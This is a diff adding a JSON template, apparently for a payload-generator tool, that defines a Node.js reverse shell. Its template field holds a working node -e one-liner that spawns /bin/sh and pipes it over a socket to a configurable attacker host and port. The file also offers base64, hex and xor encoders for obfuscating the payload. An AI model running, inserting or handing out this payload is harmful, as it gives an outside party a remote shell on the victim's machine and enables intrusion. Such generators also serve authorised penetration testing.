@@ -1,0 +1,38 @@
+{
+  "id": "revshell.node",
+  "category": "revshell",
+  "name": "Node.js reverse shell",
+  "description": "net.Socket + child_process.spawn.",
+  "fields": [
+    {
+      "name": "lhost",
+      "type": "ip",
+      "label": "LHOST",
+      "default": "0.0.0.0"
+    },
+    {
+      "name": "lport",
+      "type": "port",
+      "label": "LPORT",
+      "default": "4444"
+    }
+  ],
+  "template": "node -e 'var net=require(\"net\"),cp=require(\"child_process\"),sh=cp.spawn(\"/bin/sh\",[]),c=new net.Socket();c.connect({{lport}},\"{{lhost}}\",function(){c.pipe(sh.stdin);sh.stdout.pipe(c);sh.stderr.pipe(c);});'",
+  "outputFormats": [
+    "raw",
+    "url",
+    "base64"
+  ],
+  "encoders": [
+    "none",
+    "base64",
+    "hex",
+    "url",
+    "xor",
+    "uppercase",
+    "lowercase"
+  ],
+  "escapeContext": "shell",
+  "lineEnding": "LF",
+  "trailingNewline": false
+}
